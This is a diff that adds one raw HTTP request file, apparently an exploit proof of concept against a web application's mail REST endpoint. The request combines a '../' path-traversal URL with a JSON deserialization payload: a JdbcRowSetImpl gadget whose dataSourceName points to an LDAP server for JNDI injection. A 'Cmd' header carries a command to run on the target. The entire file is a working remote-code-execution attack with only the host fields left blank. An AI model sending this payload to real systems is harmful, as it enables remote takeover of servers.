@@ -1,0 +1,10 @@
+POST /trwfe/service/../rest/ext/mail/add/asign HTTP/1.1
+Host: 
+Content-Type: application/json
+Cmd: dir
+
+{
+    "@type": "com.sun.rowset.JdbcRowSetImpl",
+    "dataSourceName": "ldap://:8085/uhTHngWw",
+    "autoCommit": true
+}
